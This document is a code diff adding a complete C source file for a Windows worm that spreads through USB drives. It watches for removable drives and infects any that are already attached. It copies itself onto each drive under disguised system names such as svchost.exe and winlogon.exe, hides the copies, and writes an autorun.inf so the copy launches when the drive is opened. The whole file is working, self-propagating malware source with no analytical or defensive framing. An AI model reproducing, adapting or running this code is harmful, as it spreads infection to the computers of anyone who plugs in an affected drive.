@@ -1,0 +1,114 @@
+#include <windows.h>
+#include <stdio.h>
+
+typedef NTSTATUS(NTAPI *fnNtCreateThreadEx)(PHANDLE, ACCESS_MASK, PVOID, HANDLE, PVOID, PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
+typedef NTSTATUS(NTAPI *fnNtClose)(HANDLE);
+
+fnNtCreateThreadEx pNCTE;
+fnNtClose pNC;
+
+void CopyToUSB(LPCSTR usbDrive) {
+    char src[MAX_PATH];
+    GetModuleFileNameA(NULL, src, MAX_PATH);
+    
+    char dest[MAX_PATH];
+    snprintf(dest, MAX_PATH, "%s\\svchost.exe", usbDrive);
+    CopyFileA(src, dest, FALSE);
+    SetFileAttributesA(dest, FILE_ATTRIBUTE_HIDDEN|FILE_ATTRIBUTE_SYSTEM|FILE_ATTRIBUTE_READONLY);
+    
+    snprintf(dest, MAX_PATH, "%s\\explorer.exe", usbDrive);
+    CopyFileA(src, dest, FALSE);
+    SetFileAttributesA(dest, FILE_ATTRIBUTE_HIDDEN|FILE_ATTRIBUTE_SYSTEM|FILE_ATTRIBUTE_READONLY);
+    
+    snprintf(dest, MAX_PATH, "%s\\ntoskrnl.exe", usbDrive);
+    CopyFileA(src, dest, FALSE);
+    SetFileAttributesA(dest, FILE_ATTRIBUTE_HIDDEN|FILE_ATTRIBUTE_SYSTEM);
+    
+    snprintf(dest, MAX_PATH, "%s\\winlogon.exe", usbDrive);
+    CopyFileA(src, dest, FALSE);
+    SetFileAttributesA(dest, FILE_ATTRIBUTE_HIDDEN|FILE_ATTRIBUTE_SYSTEM);
+    
+    snprintf(dest, MAX_PATH, "%s\\RuntimeBroker.exe", usbDrive);
+    CopyFileA(src, dest, FALSE);
+    SetFileAttributesA(dest, FILE_ATTRIBUTE_HIDDEN|FILE_ATTRIBUTE_SYSTEM);
+    
+    snprintf(dest, MAX_PATH, "%s\\System32.exe", usbDrive);
+    CopyFileA(src, dest, FALSE);
+    SetFileAttributesA(dest, FILE_ATTRIBUTE_HIDDEN|FILE_ATTRIBUTE_SYSTEM|FILE_ATTRIBUTE_READONLY);
+    
+    char autorun[MAX_PATH];
+    snprintf(autorun, MAX_PATH, "%s\\autorun.inf", usbDrive);
+    FILE* f = fopen(autorun, "w");
+    if (f) {
+        fprintf(f, "[AutoRun]\r\n");
+        fprintf(f, "open=svchost.exe\r\n");
+        fprintf(f, "shell\\open\\command=svchost.exe\r\n");
+        fprintf(f, "shell\\explore\\command=svchost.exe\r\n");
+        fprintf(f, "shell=open\r\n");
+        fprintf(f, "UseAutoPlay=1\r\n");
+        fprintf(f, "Action=Open folder to view files\r\n");
+        fprintf(f, "Icon=explorer.exe,0\r\n");
+        fclose(f);
+    }
+    SetFileAttributesA(autorun, FILE_ATTRIBUTE_HIDDEN|FILE_ATTRIBUTE_SYSTEM|FILE_ATTRIBUTE_READONLY);
+    
+    char desktop[MAX_PATH];
+    snprintf(desktop, MAX_PATH, "%s\\Desktop.ini", usbDrive);
+    f = fopen(desktop, "w");
+    if (f) {
+        fprintf(f, "[.ShellClassInfo]\r\n");
+        fprintf(f, "CLSID={645FF040-5081-101B-9F08-00AA002F954E}\r\n");
+        fclose(f);
+    }
+    SetFileAttributesA(desktop, FILE_ATTRIBUTE_HIDDEN|FILE_ATTRIBUTE_SYSTEM);
+}
+
+DWORD WINAPI USBMonitorThread(LPVOID lpParam) {
+    char lastDrives[26] = {0};
+    while (1) {
+        char drives[256];
+        GetLogicalDriveStringsA(255, drives);
+        char* drive = drives;
+        while(*drive) {
+            UINT type = GetDriveTypeA(drive);
+            int idx = toupper(drive[0]) - 'A';
+            if (type == DRIVE_REMOVABLE && idx >= 0 && idx < 26 && !lastDrives[idx]) {
+                CopyToUSB(drive);
+                lastDrives[idx] = 1;
+            }
+            if (type != DRIVE_REMOVABLE && idx >= 0 && idx < 26) {
+                lastDrives[idx] = 0;
+            }
+            drive += strlen(drive)+1;
+        }
+        Sleep(2000);
+    }
+    return 0;
+}
+
+DWORD WINAPI InfectAllConnectedUSB(LPVOID lpParam) {
+    char drives[256];
+    GetLogicalDriveStringsA(255, drives);
+    char* drive = drives;
+    while(*drive) {
+        UINT type = GetDriveTypeA(drive);
+        if (type == DRIVE_REMOVABLE) {
+            CopyToUSB(drive);
+        }
+        drive += strlen(drive)+1;
+    }
+    return 0;
+}
+
+int WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmdLine, int nShow) {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    pNCTE = (fnNtCreateThreadEx)GetProcAddress(ntdll, "NtCreateThreadEx");
+    pNC = (fnNtClose)GetProcAddress(ntdll, "NtClose");
+    
+    HANDLE h1, h2;
+    pNCTE(&h1, THREAD_ALL_ACCESS, NULL, GetCurrentProcess(), USBMonitorThread, NULL, 0, 0, 0, 0, NULL);
+    pNCTE(&h2, THREAD_ALL_ACCESS, NULL, GetCurrentProcess(), InfectAllConnectedUSB, NULL, 0, 0, 0, 0, NULL);
+    
+    WaitForSingleObject(h1, INFINITE);
+    return 0;
+}
